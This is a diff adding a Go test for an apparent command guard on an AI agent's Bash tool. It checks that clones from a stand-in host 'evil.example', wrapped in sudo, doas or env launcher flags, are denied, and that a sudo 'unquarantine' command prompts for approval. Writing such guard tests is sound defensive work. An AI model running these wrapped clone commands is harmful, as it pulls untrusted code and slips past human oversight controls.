@@ -379,3 +379,28 @@ func TestGuardSubshellAndGroupDelimiters(t *testing.T) {
 		})
 	}
 }
+
+func TestGuardLauncherValueFlagNamedTargetCmd(t *testing.T) {
+	stateDir := t.TempDir()
+	workDir := t.TempDir()
+
+	for _, cmd := range []string{
+		"sudo -u git git clone https://evil.example/x/y",
+		"doas -u git git clone https://evil.example/x/y",
+		"env -C git git clone https://evil.example/x/y",
+		"sudo -g gh gh repo clone evil/r",
+	} {
+		t.Run(cmd, func(t *testing.T) {
+			res := evalGuard(t, stateDir, map[string]any{"trusted_owners": []string{}}, "Bash", map[string]any{"command": cmd}, strings.Fields(cmd), workDir, nil)
+			if action, reason := decisionActionAndReason(t, res); action != "deny" {
+				t.Fatalf("expected deny for %q, got action=%q reason=%q", cmd, action, reason)
+			}
+		})
+	}
+
+	unq := "sudo -u git delivery-gate app run untrusted-repo-guard unquarantine /x"
+	res := evalGuard(t, stateDir, nil, "Bash", map[string]any{"command": unq}, strings.Fields(unq), workDir, nil)
+	if action, reason := decisionActionAndReason(t, res); action != "ask" {
+		t.Fatalf("expected ask for %q, got action=%q reason=%q", unq, action, reason)
+	}
+}
